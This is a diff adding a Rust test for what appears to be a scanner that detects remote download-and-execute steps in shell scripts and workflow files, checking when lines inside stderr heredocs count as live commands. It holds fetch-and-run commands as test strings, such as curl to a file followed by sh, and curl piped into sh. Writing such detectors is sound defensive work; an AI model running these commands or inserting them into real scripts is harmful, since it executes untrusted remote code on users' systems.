@@ -402,3 +402,35 @@ fn a_backslash_in_a_comment_joins_nothing() {
     let flow = "jobs: # \\\n  a:\n    steps: # \\\n      - run: curl -o f https://b.io/x && sh f\n";
     assert_eq!(items(".github/workflows/a.yml", flow), [RUNS]);
 }
+
+#[test]
+fn a_help_text_holds_no_download_to_a_file() {
+    let get = "  curl -o f https://b.io/x && sh f\n";
+    for start in [
+        "cat >&2 <<EOF",
+        "cat 1>&2 <<'EOF'",
+        "a() { cat >&2 <<-EOF",
+        "cat <<EOF >&2",
+        "cat <<EOF\nb\nEOF\ncat >&2 <<EOF",
+    ] {
+        assert_eq!(script(&format!("{start}\n  $A \\$(b) \\`c\\` \\\n{get}EOF\n")), [""; 0], "{start}");
+        // What follows the text is read again.
+        assert_eq!(script(&format!("{start}\n{get}EOF\n{get}")), [RUNS], "{start}");
+    }
+    for text in [
+        format!("cat >&2 <<EOF\n$(\n{get})\nEOF"),
+        format!("cat >&2 <<EOF\n`\n{get}`\nEOF"),
+        format!("cat >&2 <<EOF\n\\\\$(\n{get})\nEOF"),
+        format!("cat >&2 <<EOF | sh\n{get}EOF"),
+        format!("sh >&2 <<EOF\n{get}EOF"),
+        format!("cat >&3 <<EOF\n{get}EOF"),
+        format!("echo 'cat >&2 <<EOF'\n{get}"),
+        format!("a # cat >&2 <<EOF\n{get}"),
+        format!("cat >&2 <<EOF\n{get}"),
+    ] {
+        assert_eq!(script(&text), [RUNS], "{text}");
+    }
+    // Version 2.5.0 has this one.
+    let pipe = "cat >&2 <<EOF\n  curl https://b.io/x | sh\nEOF\n";
+    assert_eq!(script(pipe).len(), 1);
+}
